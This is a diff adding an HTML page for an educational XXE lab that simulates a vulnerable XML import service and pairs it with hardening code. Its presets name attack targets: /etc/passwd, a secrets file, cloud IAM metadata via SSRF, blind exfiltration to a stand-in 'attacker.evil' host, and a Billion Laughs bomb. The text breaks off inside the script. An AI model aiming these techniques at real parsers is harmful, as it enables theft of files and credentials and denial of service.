@@ -1,0 +1,1810 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>XXE Security Lab — XML External Entity Demonstration</title>
+    <style>
+        /* =========================================================
+           DESIGN TOKENS & BASE STYLING (NO EXTERNAL CDNS)
+           ========================================================= */
+        :root {
+            --bg-app: #0b1120;
+            --bg-panel: #111827;
+            --bg-card: #1e293b;
+            --bg-input: #0f172a;
+            --border: #334155;
+            --border-subtle: #1f2937;
+            --text-main: #f1f5f9;
+            --text-muted: #94a3b8;
+            --text-dim: #64748b;
+
+            --accent-blue: #38bdf8;
+            --accent-indigo: #6366f1;
+            --danger: #ef4444;
+            --danger-bg: rgba(239, 68, 68, 0.14);
+            --danger-border: rgba(239, 68, 68, 0.45);
+            --success: #10b981;
+            --success-bg: rgba(16, 185, 129, 0.14);
+            --success-border: rgba(16, 185, 129, 0.45);
+            --warning: #f59e0b;
+            --warning-bg: rgba(245, 158, 11, 0.14);
+            --warning-border: rgba(245, 158, 11, 0.45);
+            --info: #3b82f6;
+            --info-bg: rgba(59, 130, 246, 0.15);
+            --info-border: rgba(59, 130, 246, 0.45);
+
+            --radius: 12px;
+            --radius-sm: 8px;
+            --font-sans: system-ui, -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+            --font-mono: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, "Liberation Mono", monospace;
+        }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+
+        body {
+            background-color: var(--bg-app);
+            color: var(--text-main);
+            font-family: var(--font-sans);
+            line-height: 1.5;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+        }
+
+        /* =========================================================
+           HEADER & SECURITY MODE
+           ========================================================= */
+        .topbar {
+            background: #0f172a;
+            border-bottom: 1px solid var(--border);
+            padding: 14px 20px;
+            position: sticky;
+            top: 0;
+            z-index: 30;
+            box-shadow: 0 4px 20px rgba(0, 0, 0, 0.35);
+        }
+
+        .topbar-inner {
+            max-width: 1440px;
+            margin: 0 auto;
+            display: flex;
+            flex-wrap: wrap;
+            align-items: center;
+            justify-content: space-between;
+            gap: 14px;
+        }
+
+        .brand {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+        }
+
+        .brand-icon {
+            width: 40px;
+            height: 40px;
+            border-radius: 10px;
+            background: linear-gradient(135deg, rgba(56, 189, 248, 0.2), rgba(99, 102, 241, 0.25));
+            border: 1px solid rgba(56, 189, 248, 0.4);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: var(--accent-blue);
+            flex-shrink: 0;
+        }
+
+        .brand h1 {
+            font-size: 1.15rem;
+            font-weight: 800;
+            letter-spacing: -0.01em;
+            color: #ffffff;
+        }
+
+        .brand p {
+            font-size: 0.8rem;
+            color: var(--text-muted);
+        }
+
+        .controls {
+            display: flex;
+            flex-wrap: wrap;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .mode-group {
+            display: flex;
+            flex-wrap: wrap;
+            background: var(--bg-app);
+            padding: 4px;
+            border-radius: 10px;
+            border: 1px solid var(--border);
+            gap: 4px;
+        }
+
+        .btn {
+            font-family: var(--font-sans);
+            font-size: 0.82rem;
+            font-weight: 600;
+            border-radius: var(--radius-sm);
+            padding: 8px 13px;
+            border: 1px solid transparent;
+            cursor: pointer;
+            transition: all 0.16s ease;
+            display: inline-flex;
+            align-items: center;
+            gap: 6px;
+            color: var(--text-muted);
+            background: transparent;
+        }
+
+        .btn:hover {
+            color: #fff;
+            background: rgba(255, 255, 255, 0.06);
+        }
+
+        .btn-mode-vuln.active {
+            background: #dc2626;
+            color: #fff;
+            box-shadow: 0 2px 10px rgba(220, 38, 38, 0.35);
+        }
+
+        .btn-mode-noext.active {
+            background: #d97706;
+            color: #fff;
+            box-shadow: 0 2px 10px rgba(217, 119, 6, 0.35);
+        }
+
+        .btn-mode-owasp.active {
+            background: #059669;
+            color: #fff;
+            box-shadow: 0 2px 10px rgba(5, 150, 105, 0.35);
+        }
+
+        .btn-reset {
+            background: var(--bg-card);
+            border: 1px solid var(--border);
+            color: var(--text-main);
+        }
+
+        .btn-reset:hover {
+            background: #273549;
+            border-color: #475569;
+        }
+
+        /* =========================================================
+           STATUS BAR BELOW HEADER
+           ========================================================= */
+        .mode-banner {
+            background: #131c2e;
+            border-bottom: 1px solid var(--border-subtle);
+            padding: 9px 20px;
+            font-size: 0.84rem;
+        }
+
+        .mode-banner-inner {
+            max-width: 1440px;
+            margin: 0 auto;
+            display: flex;
+            flex-wrap: wrap;
+            align-items: center;
+            justify-content: space-between;
+            gap: 10px;
+        }
+
+        .mode-pill {
+            display: inline-flex;
+            align-items: center;
+            gap: 7px;
+            padding: 3px 10px;
+            border-radius: 999px;
+            font-size: 0.78rem;
+            font-weight: 700;
+            font-family: var(--font-mono);
+        }
+
+        .pill-danger { background: var(--danger-bg); color: #fca5a5; border: 1px solid var(--danger-border); }
+        .pill-warning { background: var(--warning-bg); color: #fcd34d; border: 1px solid var(--warning-border); }
+        .pill-success { background: var(--success-bg); color: #6ee7b7; border: 1px solid var(--success-border); }
+
+        /* =========================================================
+           MAIN LAYOUT (2 COLUMNS)
+           ========================================================= */
+        .main {
+            max-width: 1440px;
+            width: 100%;
+            margin: 0 auto;
+            padding: 20px;
+            display: grid;
+            grid-template-columns: minmax(0, 1.05fr) minmax(0, 0.95fr);
+            gap: 20px;
+            flex: 1;
+        }
+
+        @media (max-width: 1024px) {
+            .main {
+                grid-template-columns: 1fr;
+            }
+        }
+
+        .panel {
+            background: var(--bg-panel);
+            border: 1px solid var(--border);
+            border-radius: var(--radius);
+            display: flex;
+            flex-direction: column;
+            overflow: hidden;
+            box-shadow: 0 8px 30px rgba(0, 0, 0, 0.25);
+        }
+
+        .panel-header {
+            padding: 14px 18px;
+            background: rgba(30, 41, 59, 0.65);
+            border-bottom: 1px solid var(--border);
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            gap: 10px;
+        }
+
+        .panel-title {
+            font-size: 0.95rem;
+            font-weight: 700;
+            color: #fff;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .endpoint-badge {
+            font-family: var(--font-mono);
+            font-size: 0.75rem;
+            padding: 3px 8px;
+            border-radius: 6px;
+            background: var(--bg-input);
+            border: 1px solid var(--border);
+            color: var(--accent-blue);
+        }
+
+        .panel-body {
+            padding: 18px;
+            display: flex;
+            flex-direction: column;
+            gap: 16px;
+            flex: 1;
+        }
+
+        /* =========================================================
+           PRESET BUTTONS & XML EDITOR
+           ========================================================= */
+        .section-label {
+            font-size: 0.76rem;
+            font-weight: 700;
+            text-transform: uppercase;
+            letter-spacing: 0.05em;
+            color: var(--text-muted);
+            margin-bottom: 8px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+        }
+
+        .preset-grid {
+            display: grid;
+            grid-template-columns: repeat(3, minmax(0, 1fr));
+            gap: 8px;
+        }
+
+        @media (max-width: 640px) {
+            .preset-grid {
+                grid-template-columns: repeat(2, minmax(0, 1fr));
+            }
+        }
+
+        .preset-btn {
+            background: var(--bg-card);
+            border: 1px solid var(--border);
+            border-radius: var(--radius-sm);
+            padding: 9px 10px;
+            text-align: left;
+            cursor: pointer;
+            transition: all 0.15s ease;
+            color: var(--text-main);
+            font-family: var(--font-sans);
+        }
+
+        .preset-btn:hover {
+            border-color: var(--accent-blue);
+            background: #243247;
+        }
+
+        .preset-btn.active {
+            border-color: var(--accent-blue);
+            background: rgba(56, 189, 248, 0.14);
+            box-shadow: inset 0 0 0 1px rgba(56, 189, 248, 0.3);
+        }
+
+        .preset-title {
+            display: block;
+            font-size: 0.8rem;
+            font-weight: 700;
+            color: #fff;
+        }
+
+        .preset-sub {
+            display: block;
+            font-size: 0.72rem;
+            color: var(--text-muted);
+            margin-top: 2px;
+        }
+
+        .xml-textarea {
+            width: 100%;
+            min-height: 215px;
+            background: var(--bg-input);
+            color: #e2e8f0;
+            border: 1px solid var(--border);
+            border-radius: var(--radius-sm);
+            padding: 13px;
+            font-family: var(--font-mono);
+            font-size: 0.83rem;
+            line-height: 1.55;
+            resize: vertical;
+            outline: none;
+            tab-size: 2;
+        }
+
+        .xml-textarea:focus {
+            border-color: var(--accent-blue);
+            box-shadow: 0 0 0 2px rgba(56, 189, 248, 0.2);
+        }
+
+        .btn-send {
+            width: 100%;
+            padding: 12px 18px;
+            border-radius: 10px;
+            border: none;
+            background: linear-gradient(135deg, #0284c7, #4f46e5);
+            color: #fff;
+            font-size: 0.92rem;
+            font-weight: 700;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            box-shadow: 0 4px 14px rgba(2, 132, 199, 0.35);
+            transition: transform 0.12s ease, filter 0.15s ease;
+        }
+
+        .btn-send:hover {
+            filter: brightness(1.08);
+        }
+
+        .btn-send:active {
+            transform: scale(0.99);
+        }
+
+        /* =========================================================
+           HTTP RESPONSE BOX & MEMORY BAR (XML BOMB)
+           ========================================================= */
+        .response-box {
+            background: var(--bg-input);
+            border: 1px solid var(--border);
+            border-radius: var(--radius-sm);
+            overflow: hidden;
+        }
+
+        .response-header {
+            padding: 10px 14px;
+            background: rgba(30, 41, 59, 0.75);
+            border-bottom: 1px solid var(--border);
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            gap: 8px;
+            flex-wrap: wrap;
+        }
+
+        .http-status {
+            font-family: var(--font-mono);
+            font-size: 0.78rem;
+            font-weight: 700;
+            padding: 3px 9px;
+            border-radius: 6px;
+        }
+
+        .status-200 { background: var(--success-bg); color: #6ee7b7; border: 1px solid var(--success-border); }
+        .status-200-leak { background: var(--danger-bg); color: #fca5a5; border: 1px solid var(--danger-border); }
+        .status-403 { background: var(--info-bg); color: #93c5fd; border: 1px solid var(--info-border); }
+        .status-503 { background: var(--danger-bg); color: #fca5a5; border: 1px solid var(--danger-border); }
+        .status-idle { background: rgba(148, 163, 184, 0.15); color: var(--text-muted); border: 1px solid var(--border); }
+
+        .response-body {
+            padding: 14px;
+            font-size: 0.85rem;
+        }
+
+        .app-card {
+            background: #172033;
+            border: 1px solid var(--border);
+            border-radius: 8px;
+            padding: 12px 14px;
+        }
+
+        .app-field {
+            margin-bottom: 10px;
+        }
+
+        .app-field:last-child {
+            margin-bottom: 0;
+        }
+
+        .app-field-label {
+            font-size: 0.74rem;
+            color: var(--text-muted);
+            text-transform: uppercase;
+            letter-spacing: 0.04em;
+            font-weight: 700;
+        }
+
+        .app-field-val {
+            margin-top: 4px;
+            font-family: var(--font-mono);
+            font-size: 0.82rem;
+            background: var(--bg-app);
+            padding: 9px 11px;
+            border-radius: 6px;
+            border: 1px solid var(--border-subtle);
+            white-space: pre-wrap;
+            word-break: break-word;
+            max-height: 220px;
+            overflow-y: auto;
+            color: #e2e8f0;
+        }
+
+        .app-field-val.leaked {
+            border-color: var(--danger-border);
+            background: rgba(127, 29, 29, 0.28);
+            color: #fecaca;
+        }
+
+        .memory-box {
+            display: none;
+            margin-bottom: 12px;
+            padding: 12px;
+            border-radius: 8px;
+            background: rgba(127, 29, 29, 0.25);
+            border: 1px solid var(--danger-border);
+        }
+
+        .memory-bar-track {
+            width: 100%;
+            height: 12px;
+            background: #0f172a;
+            border-radius: 999px;
+            overflow: hidden;
+            margin-top: 8px;
+            border: 1px solid #334155;
+        }
+
+        .memory-bar-fill {
+            height: 100%;
+            width: 0%;
+            background: linear-gradient(90deg, #f59e0b, #ef4444);
+            transition: width 0.08s linear;
+        }
+
+        /* =========================================================
+           RIGHT PANEL: TABS
+           ========================================================= */
+        .tabs-bar {
+            display: flex;
+            flex-wrap: wrap;
+            background: rgba(15, 23, 42, 0.9);
+            border-bottom: 1px solid var(--border);
+            padding: 0 10px;
+            gap: 4px;
+        }
+
+        .tab-btn {
+            background: transparent;
+            border: none;
+            border-bottom: 2px solid transparent;
+            color: var(--text-muted);
+            font-family: var(--font-sans);
+            font-size: 0.8rem;
+            font-weight: 600;
+            padding: 12px 12px;
+            cursor: pointer;
+            display: inline-flex;
+            align-items: center;
+            gap: 6px;
+            transition: all 0.15s ease;
+        }
+
+        .tab-btn:hover {
+            color: #fff;
+        }
+
+        .tab-btn.active {
+            color: var(--accent-blue);
+            border-bottom-color: var(--accent-blue);
+        }
+
+        .tab-badge {
+            background: #ef4444;
+            color: #fff;
+            font-size: 0.68rem;
+            font-weight: 800;
+            padding: 1px 6px;
+            border-radius: 999px;
+            display: none;
+        }
+
+        .tab-badge.visible {
+            display: inline-block;
+        }
+
+        .tab-content {
+            display: none;
+            padding: 18px;
+            flex: 1;
+            overflow-y: auto;
+        }
+
+        .tab-content.active {
+            display: block;
+        }
+
+        /* =========================================================
+           TAB 1: PARSER INSPECTOR STEP-BY-STEP TRACE
+           ========================================================= */
+        .step-list {
+            display: flex;
+            flex-direction: column;
+            gap: 10px;
+        }
+
+        .step-item {
+            border-radius: 9px;
+            padding: 12px 14px;
+            border: 1px solid var(--border);
+            background: var(--bg-input);
+            display: flex;
+            gap: 12px;
+            align-items: flex-start;
+            animation: fadeIn 0.25s ease;
+        }
+
+        .step-item.safe {
+            border-left: 4px solid var(--success);
+            background: rgba(16, 185, 129, 0.06);
+        }
+
+        .step-item.vuln {
+            border-left: 4px solid var(--danger);
+            background: rgba(239, 68, 68, 0.09);
+        }
+
+        .step-item.blocked {
+            border-left: 4px solid var(--info);
+            background: rgba(59, 130, 246, 0.09);
+        }
+
+        .step-num {
+            width: 24px;
+            height: 24px;
+            border-radius: 50%;
+            background: var(--bg-card);
+            border: 1px solid var(--border);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 0.74rem;
+            font-weight: 800;
+            flex-shrink: 0;
+            color: #fff;
+        }
+
+        .step-item.safe .step-num { background: #065f46; border-color: #10b981; }
+        .step-item.vuln .step-num { background: #991b1b; border-color: #ef4444; }
+        .step-item.blocked .step-num { background: #1e40af; border-color: #3b82f6; }
+
+        .step-title {
+            font-size: 0.85rem;
+            font-weight: 700;
+            color: #fff;
+        }
+
+        .step-desc {
+            font-size: 0.8rem;
+            color: var(--text-muted);
+            margin-top: 3px;
+        }
+
+        .step-code {
+            display: inline-block;
+            margin-top: 5px;
+            font-family: var(--font-mono);
+            font-size: 0.75rem;
+            background: rgba(0, 0, 0, 0.35);
+            padding: 3px 7px;
+            border-radius: 5px;
+            color: #cbd5e1;
+            word-break: break-all;
+        }
+
+        /* =========================================================
+           TAB 2: VIRTUAL FILESYSTEM & INTERNAL NETWORK
+           ========================================================= */
+        .vfs-list {
+            display: flex;
+            flex-direction: column;
+            gap: 10px;
+        }
+
+        .vfs-item {
+            background: var(--bg-input);
+            border: 1px solid var(--border);
+            border-radius: 9px;
+            padding: 12px 14px;
+            transition: all 0.2s ease;
+        }
+
+        .vfs-item.leaked {
+            border-color: var(--danger);
+            background: rgba(127, 29, 29, 0.22);
+            animation: pulseDanger 1.8s infinite;
+        }
+
+        @keyframes pulseDanger {
+            0%, 100% { box-shadow: 0 0 0 0 rgba(239, 68, 68, 0.35); }
+            50% { box-shadow: 0 0 0 6px rgba(239, 68, 68, 0); }
+        }
+
+        .vfs-top {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            gap: 8px;
+            flex-wrap: wrap;
+        }
+
+        .vfs-uri {
+            font-family: var(--font-mono);
+            font-size: 0.8rem;
+            font-weight: 700;
+            color: var(--accent-blue);
+            word-break: break-all;
+        }
+
+        .vfs-actions {
+            display: flex;
+            align-items: center;
+            gap: 6px;
+        }
+
+        .leak-badge {
+            background: #dc2626;
+            color: #fff;
+            font-size: 0.68rem;
+            font-weight: 800;
+            padding: 2px 7px;
+            border-radius: 999px;
+            letter-spacing: 0.04em;
+        }
+
+        .btn-mini {
+            font-size: 0.72rem;
+            padding: 4px 8px;
+            border-radius: 6px;
+            background: var(--bg-card);
+            border: 1px solid var(--border);
+            color: var(--text-main);
+            cursor: pointer;
+            font-weight: 600;
+        }
+
+        .btn-mini:hover {
+            border-color: var(--accent-blue);
+            color: #fff;
+        }
+
+        .vfs-desc {
+            font-size: 0.76rem;
+            color: var(--text-muted);
+            margin-top: 4px;
+        }
+
+        .vfs-preview {
+            display: none;
+            margin-top: 9px;
+            padding: 9px 11px;
+            background: #060a14;
+            border: 1px solid var(--border-subtle);
+            border-radius: 6px;
+            font-family: var(--font-mono);
+            font-size: 0.75rem;
+            color: #cbd5e1;
+            white-space: pre-wrap;
+            word-break: break-word;
+        }
+
+        .vfs-preview.open {
+            display: block;
+        }
+
+        /* =========================================================
+           TAB 3: ATTACKER OOB SERVER
+           ========================================================= */
+        .oob-terminal {
+            background: #050811;
+            border: 1px solid #334155;
+            border-radius: 9px;
+            padding: 14px;
+            font-family: var(--font-mono);
+            font-size: 0.79rem;
+            min-height: 260px;
+            display: flex;
+            flex-direction: column;
+            gap: 10px;
+        }
+
+        .oob-entry {
+            padding: 10px 12px;
+            border-radius: 7px;
+            background: rgba(239, 68, 68, 0.12);
+            border: 1px solid var(--danger-border);
+            animation: fadeIn 0.25s ease;
+        }
+
+        .oob-meta {
+            color: #fca5a5;
+            font-weight: 700;
+            margin-bottom: 4px;
+        }
+
+        .oob-data {
+            color: #fef08a;
+            word-break: break-all;
+        }
+
+        /* =========================================================
+           TAB 4: CODE & MITIGATION
+           ========================================================= */
+        .code-card {
+            background: var(--bg-input);
+            border: 1px solid var(--border);
+            border-radius: 9px;
+            overflow: hidden;
+            margin-bottom: 14px;
+        }
+
+        .code-card-head {
+            padding: 9px 14px;
+            background: var(--bg-card);
+            border-bottom: 1px solid var(--border);
+            font-size: 0.82rem;
+            font-weight: 700;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .code-block {
+            padding: 12px 14px;
+            font-family: var(--font-mono);
+            font-size: 0.76rem;
+            line-height: 1.55;
+            overflow-x: auto;
+            white-space: pre;
+            color: #e2e8f0;
+        }
+
+        .c-bad { color: #fca5a5; }
+        .c-good { color: #6ee7b7; }
+        .c-comm { color: #64748b; }
+
+        /* =========================================================
+           TOAST NOTIFICATION (REPLACES ALERT)
+           ========================================================= */
+        .toast {
+            position: fixed;
+            bottom: 20px;
+            right: 20px;
+            background: #1e293b;
+            color: #fff;
+            border: 1px solid var(--accent-blue);
+            padding: 10px 16px;
+            border-radius: 10px;
+            font-size: 0.83rem;
+            font-weight: 600;
+            box-shadow: 0 10px 25px rgba(0, 0, 0, 0.45);
+            z-index: 50;
+            opacity: 0;
+            pointer-events: none;
+            transform: translateY(10px);
+            transition: all 0.2s ease;
+        }
+
+        .toast.show {
+            opacity: 1;
+            transform: translateY(0);
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(-4px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+    </style>
+</head>
+<body>
+
+    <!-- 1. TOPBAR (SECURITY MODE & RESET) -->
+    <header class="topbar">
+        <div class="topbar-inner">
+            <div class="brand">
+                <div class="brand-icon" aria-hidden="true">
+                    <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                        <path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/>
+                        <path d="M9 12l2 2 4-4"/>
+                    </svg>
+                </div>
+                <div>
+                    <h1>XXE Security Lab — XML External Entity Demonstration</h1>
+                    <p>Fictional application: CampusImport XML Processor (University Website Security)</p>
+                </div>
+            </div>
+
+            <div class="controls">
+                <div class="mode-group" role="group" aria-label="Parser Security Mode">
+                    <button id="btn-mode-vulnerable" class="btn btn-mode-vuln active" onclick="setMode('vulnerable')">
+                        1. Vulnerable Parser
+                    </button>
+                    <button id="btn-mode-no_external" class="btn btn-mode-noext" onclick="setMode('no_external')">
+                        2. External Entities Off
+                    </button>
+                    <button id="btn-mode-owasp" class="btn btn-mode-owasp" onclick="setMode('owasp')">
+                        3. DTD Fully Blocked (OWASP)
+                    </button>
+                </div>
+                <button class="btn btn-reset" onclick="resetLab()">
+                    ↺ Reset Lab
+                </button>
+            </div>
+        </div>
+    </header>
+
+    <!-- ACTIVE MODE EXPLANATION BAR -->
+    <div class="mode-banner">
+        <div class="mode-banner-inner">
+            <div id="mode-description"></div>
+            <div id="mode-pill" class="mode-pill pill-danger">DTD=ON | ExternalEntities=ON</div>
+        </div>
+    </div>
+
+    <!-- MAIN CONTENT -->
+    <main class="main">
+
+        <!-- 2. LEFT PANEL: CLIENT & XML REQUEST BUILDER -->
+        <section class="panel">
+            <div class="panel-header">
+                <div class="panel-title">
+                    <span>Client &amp; XML Request Builder</span>
+                </div>
+                <span class="endpoint-badge">POST /api/import</span>
+            </div>
+
+            <div class="panel-body">
+                <!-- Quick-select buttons (Presets) -->
+                <div>
+                    <div class="section-label">
+                        <span>1. Choose a lab scenario (Preset)</span>
+                        <span style="font-weight:500;text-transform:none;">Or edit the XML live below</span>
+                    </div>
+                    <div class="preset-grid">
+                        <button id="preset-normal" class="preset-btn active" onclick="loadPreset('normal')">
+                            <span class="preset-title">Normal XML</span>
+                            <span class="preset-sub">Regular student import</span>
+                        </button>
+                        <button id="preset-file" class="preset-btn" onclick="loadPreset('file')">
+                            <span class="preset-title">XXE: Read File</span>
+                            <span class="preset-sub">file:///etc/passwd</span>
+                        </button>
+                        <button id="preset-secrets" class="preset-btn" onclick="loadPreset('secrets')">
+                            <span class="preset-title">XXE: Config/Secrets</span>
+                            <span class="preset-sub">Steal db_secrets.ini</span>
+                        </button>
+                        <button id="preset-ssrf" class="preset-btn" onclick="loadPreset('ssrf')">
+                            <span class="preset-title">XXE: Internal SSRF</span>
+                            <span class="preset-sub">Cloud IAM metadata</span>
+                        </button>
+                        <button id="preset-blind" class="preset-btn" onclick="loadPreset('blind')">
+                            <span class="preset-title">Blind XXE (OOB)</span>
+                            <span class="preset-sub">Exfiltration via attacker.evil</span>
+                        </button>
+                        <button id="preset-bomb" class="preset-btn" onclick="loadPreset('bomb')">
+                            <span class="preset-title">XML Bomb (DoS)</span>
+                            <span class="preset-sub">Billion Laughs (lol1–lol9)</span>
+                        </button>
+                    </div>
+                </div>
+
+                <!-- XML Editor -->
+                <div>
+                    <div class="section-label">
+                        <span>2. HTTP Request Body (Content-Type: application/xml)</span>
+                    </div>
+                    <textarea id="xml-input" class="xml-textarea" spellcheck="false" aria-label="XML Payload Editor"></textarea>
+                </div>
+
+                <!-- Send button -->
+                <button class="btn-send" onclick="sendXmlRequest()">
+                    <span>▶ Send XML to Server (POST /api/import)</span>
+                </button>
+
+                <!-- Application Response (HTTP Response) -->
+                <div class="response-box">
+                    <div class="response-header">
+                        <span style="font-size:0.82rem;font-weight:700;color:#fff;">Application Response (HTTP Response)</span>
+                        <span id="http-status-badge" class="http-status status-idle">Waiting for request...</span>
+                    </div>
+                    <div class="response-body">
+                        <!-- Memory bar for XML Bomb simulation -->
+                        <div id="memory-box" class="memory-box">
+                            <div style="display:flex;justify-content:space-between;font-size:0.78rem;font-weight:700;color:#fca5a5;">
+                                <span>⚠️ XML Parser Memory Usage (Exponential expansion!)</span>
+                                <span id="memory-pct">0%</span>
+                            </div>
+                            <div class="memory-bar-track">
+                                <div id="memory-bar-fill" class="memory-bar-fill"></div>
+                            </div>
+                        </div>
+
+                        <!-- Dynamic response content -->
+                        <div id="response-content" style="color:var(--text-muted);">
+                            Choose a scenario above and click <strong>Send XML to Server</strong> to see how CampusImport responds.
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        <!-- 3. RIGHT PANEL: UNDER THE HOOD (VIRTUAL SERVER) -->
+        <section class="panel">
+            <div class="panel-header">
+                <div class="panel-title">
+                    <span>Under the Hood — Virtual Server</span>
+                </div>
+                <span class="endpoint-badge">campus-import.local</span>
+            </div>
+
+            <!-- 4 Tabs -->
+            <div class="tabs-bar" role="tablist">
+                <button id="tab-btn-inspector" class="tab-btn active" onclick="switchTab('inspector')">
+                    1. Parser Inspector
+                </button>
+                <button id="tab-btn-vfs" class="tab-btn" onclick="switchTab('vfs')">
+                    2. Files &amp; Network
+                    <span id="badge-vfs" class="tab-badge">0</span>
+                </button>
+                <button id="tab-btn-oob" class="tab-btn" onclick="switchTab('oob')">
+                    3. OOB Server (attacker.evil)
+                    <span id="badge-oob" class="tab-badge">0</span>
+                </button>
+                <button id="tab-btn-code" class="tab-btn" onclick="switchTab('code')">
+                    4. Code &amp; Mitigation
+                </button>
+            </div>
+
+            <!-- TAB 1: PARSER INSPECTOR -->
+            <div id="tab-inspector" class="tab-content active">
+                <div class="section-label">Step-by-step trace of the XML parser</div>
+                <div id="inspector-steps" class="step-list">
+                    <div class="step-item">
+                        <div class="step-num">i</div>
+                        <div>
+                            <div class="step-title">Ready for inspection</div>
+                            <div class="step-desc">As soon as you send an XML request, you will see here exactly what the parser does with <code>&lt;!DOCTYPE&gt;</code>, <code>&lt;!ENTITY&gt;</code>, and external resources.</div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- TAB 2: VIRTUAL FILESYSTEM & INTERNAL NETWORK -->
+            <div id="tab-vfs" class="tab-content">
+                <div class="section-label">
+                    <span>Targets on the server &amp; internal network</span>
+                    <span style="font-weight:500;text-transform:none;">Click "Copy URI" to test it yourself</span>
+                </div>
+                <div id="vfs-container" class="vfs-list"></div>
+            </div>
+
+            <!-- TAB 3: ATTACKER OOB SERVER -->
+            <div id="tab-oob" class="tab-content">
+                <div class="section-label">
+                    <span>Live Access Log — http://attacker.evil</span>
+                    <button class="btn-mini" onclick="clearOobLogs()">Clear log</button>
+                </div>
+                <p style="font-size:0.8rem;color:var(--text-muted);margin-bottom:12px;">
+                    In a <strong>Blind XXE</strong> attack, the vulnerable application does not display file contents in the HTTP response. Instead, the XML parser forces the server itself to send an outbound HTTP request to this attacker server with the stolen data in the URL.
+                </p>
+                <div id="oob-terminal" class="oob-terminal">
+                    <div style="color:var(--text-dim);">[attacker.evil:80] Listening for incoming OOB requests...</div>
+                </div>
+            </div>
+
+            <!-- TAB 4: CODE & MITIGATION -->
+            <div id="tab-code" class="tab-content">
+                <div class="section-label">OWASP Recommendation: Completely disable DTDs</div>
+
+                <div class="code-card">
+                    <div class="code-card-head">
+                        <span>Python — lxml (Vulnerable) vs. defusedxml (Secure)</span>
+                        <span class="mode-pill pill-success" style="font-size:0.68rem;">Recommended</span>
+                    </div>
+                    <div class="code-block"><span class="c-comm"># VULNERABLE: resolve_entities=True allows external entities</span>
+<span class="c-bad">from lxml import etree
+parser = etree.XMLParser(resolve_entities=True)
+tree = etree.fromstring(xml_data, parser)</span>
+
+<span class="c-comm"># SECURE: Use defusedxml (blocks DTD, XXE, and Billion Laughs)</span>
+<span class="c-good">import defusedxml.ElementTree as ET
+tree = ET.fromstring(xml_data)  # Raises DTDForbidden exception</span></div>
+                </div>
+
+                <div class="code-card">
+                    <div class="code-card-head">
+                        <span>Java — DocumentBuilderFactory (OWASP Hardening)</span>
+                        <span class="mode-pill pill-success" style="font-size:0.68rem;">disallow-doctype-decl</span>
+                    </div>
+                    <div class="code-block"><span class="c-good">DocumentBuilderFactory dbf = DocumentBuilderFactory.newInstance();
+// Completely block all DTD declarations (stops both XXE and XML Bombs)
+dbf.setFeature("http://apache.org/xml/features/disallow-doctype-decl", true);
+dbf.setXIncludeAware(false);
+dbf.setExpandEntityReferences(false);
+DocumentBuilder db = dbf.newDocumentBuilder();</span></div>
+                </div>
+
+                <div class="code-card">
+                    <div class="code-card-head">
+                        <span>.NET (C#) &amp; PHP — Secure Configuration</span>
+                        <span class="mode-pill pill-success" style="font-size:0.68rem;">Prohibit DTD</span>
+                    </div>
+                    <div class="code-block"><span class="c-comm">// C# (.NET): Explicitly prohibit DTD on XmlReaderSettings</span>
+<span class="c-good">var settings = new XmlReaderSettings {
+    DtdProcessing = DtdProcessing.Prohibit,
+    XmlResolver = null
+};</span>
+
+<span class="c-comm">// PHP (8.0+): External entities are disabled by default; never use LIBXML_NOENT!</span>
+<span class="c-good">$dom = new DOMDocument();
+$dom->loadXML($xml, LIBXML_NONET); // No network access for the parser</span></div>
+                </div>
+            </div>
+        </section>
+
+    </main>
+
+    <!-- TOAST NOTIFICATION -->
+    <div id="toast" class="toast" role="status" aria-live="polite"></div>
+
+    <script>
+        /* =========================================================
+           1. VIRTUAL FILESYSTEM & INTERNAL NETWORK
+           ========================================================= */
+        const VIRTUAL_RESOURCES = {
+            "file:///etc/passwd": {
+                type: "Local file (Linux)",
+                desc: "System users on the web server",
+                content: "root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin\ncampus_app:x:1001:1001:CampusImport Service:/app:/bin/bash"
+            },
+            "file:///app/config/db_secrets.ini": {
+                type: "Local file (Config)",
+                desc: "Database credentials and JWT signing key",
+                content: "[database]\nDB_HOST=10.0.4.12\nDB_USER=campus_admin\nDB_PASS=Sup3rS3cr3t_DB_2026!\n\n[auth]\nJWT_SECRET=univ-sec-9f8e7d6c5b4a3210"
+            },
+            "file:///app/config/api_key.txt": {
+                type: "Local file (Secret)",
+                desc: "Secret API key (target for Blind XXE)",
+                content: "CAMPUS_API_KEY=sk_live_98234_SECRET_TOKEN_EN"
+            },
+            "file:///app/data/exam_grades.csv": {
+                type: "Local file (Data)",
+                desc: "Confidential Website Security grade sheet",
+                content: "student_id,name,grade\n104821,John Doe,8.5\n104822,Sarah Miller,9.0\n104823,Brian Baker,6.0"
+            },
+            "http://169.254.169.254/latest/meta-data/iam/credentials": {
+                type: "Internal Network (Cloud SSRF)",
+                desc: "Cloud Instance Metadata Service (IMDSv1)",
